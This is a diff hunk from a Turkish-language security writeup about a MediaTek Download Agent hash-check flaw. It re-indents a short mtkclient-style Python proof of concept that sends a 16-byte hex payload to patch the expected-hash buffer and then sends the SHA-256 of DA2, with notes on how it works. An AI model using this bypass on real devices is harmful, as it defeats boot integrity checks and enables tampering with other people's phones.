@@ -23,13 +23,13 @@ Etkilenen loader'larda unchecked address ve size, hash slot'unun ötesinde attac
 ## Minimal PoC pattern (mtkclient-style)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - 16-byte `payload`, ücretli-tool workflow içinde gözlemlenen ve yayımlanmış implementation tarafından beklenen-hash buffer'ını patch etmek için kullanılan blob'u yeniden üretir. Bu, loader'a özgüdür; her SoC veya DA için taşınabilir bir hash-slot patch'i değildir.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` ham byte'lar gönderir (hex değil); böylece DA1 patch'lenmiş buffer ile karşılaştırma yapar.
